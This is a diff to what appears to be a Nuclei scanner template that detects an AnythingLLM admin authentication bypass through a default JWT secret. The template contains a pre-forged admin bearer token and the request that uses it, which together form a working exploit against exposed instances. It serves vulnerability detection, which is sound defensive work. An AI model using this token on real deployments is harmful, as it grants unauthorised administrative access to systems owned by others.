@@ -1,4 +1,5 @@
 id: anythingllm-default-jwt-admin
+
 info:
   name: AnythingLLM - Admin Authentication Bypass (Default JWT Secret)
   author: Hebing123
@@ -11,17 +12,19 @@ info:
     - https://github.com/Mintplex-Labs/anything-llm/blob/v1.20.0/server/.env.example#L2
     - https://github.com/Mintplex-Labs/anything-llm/blob/v1.20.0/cloud-deployments/k8/manifest.yaml#L157-L158
   classification:
+    cwe-id: CWE-798
     cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
     cvss-score: 9.8
-    cwe-id: CWE-798
   metadata:
     max-request: 1
-    product: anythingllm
     vendor: mintplex_labs
+    product: anythingllm
     verified: true
-  tags: admin,anythingllm,auth-bypass,default-jwt,jwt,misconfig,vuln
+  tags: anythingllm,default-jwt,jwt,auth-bypass,admin,misconfig,vuln
+
 variables:
   token: eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpZCI6MSwiaWF0IjoxNzgwMDAwMDAwfQ.cyGf3dTLTxD9mtPa9otr3ON4PGnXg_OZLdDutneLlrg
+
 http:
   - raw:
       - |
@@ -29,6 +32,7 @@ http:
         Host: {{Hostname}}
         Accept: application/json
         Authorization: Bearer {{token}}
+
     matchers-condition: and
     matchers:
       - type: word
@@ -39,11 +43,13 @@ http:
           - '"role":"admin"'
           - '"username":"'
         condition: and
+
       - type: word
         part: content_type
         words:
           - application/json
+
       - type: status
         status:
           - 200
-        # digest: 490a0046304402207a7ff8420bea2d1968895673237d77185fdcf3c56ff83fec711d5fba3d4d7cf102207e5342e0e2fa7dd0206d48bcb1b9a70d539f81288fee4214c2058bdd0cd603f4:922c64590222798bb761d5b6d8e72950
+# digest: 490a0046304402207a7ff8420bea2d1968895673237d77185fdcf3c56ff83fec711d5fba3d4d7cf102207e5342e0e2fa7dd0206d48bcb1b9a70d539f81288fee4214c2058bdd0cd603f4:922c64590222798bb761d5b6d8e72950
